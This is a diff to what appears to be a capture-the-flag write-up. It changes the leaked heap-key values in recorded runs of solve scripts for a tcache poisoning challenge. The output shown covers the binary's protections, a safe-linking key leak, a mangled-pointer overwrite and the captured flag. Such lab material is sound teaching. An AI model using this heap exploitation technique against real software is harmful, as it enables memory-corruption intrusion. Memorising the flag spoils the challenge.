@@ -125,7 +125,7 @@ $ python3 solves/s11_tcache_poisoning.py
 protections: arch=amd64 RELRO=Partial canary=False NX=True PIE=False
     &target (no PIE: fixed): 0x4040a0
 [*] Tcache bin now: note1 -> note0 -> NULL. note0's next = (addr >> 12) ^ NULL = the heap key
-    leaked key (heap address >> 12): 0x1311d
+    leaked key (heap address >> 12): 0x33c9c
 [*] Overwrite note1's next with mangle(target) = key ^ target (both chunks sit in the same heap page)
     unlock: b'FLAG{poisoned_tcache_points_anywhere}\n\n1) alloc  2) free  3) edit  4) show  5) unlock  6) quit\n> '
 [+] FLAG: FLAG{poisoned_tcache_points_anywhere}
@@ -169,7 +169,7 @@ Output of the verified run:
 ```text
 $ bash solves/s11_tcache_poisoning.sh
 [*] &target = 0x00000000004040a0
-[*] leaked key 0x00000000000083de
+[*] leaked key 0x000000000002b522
 FLAG{poisoned_tcache_points_anywhere}
 [+] FLAG: FLAG{poisoned_tcache_points_anywhere}
 ```
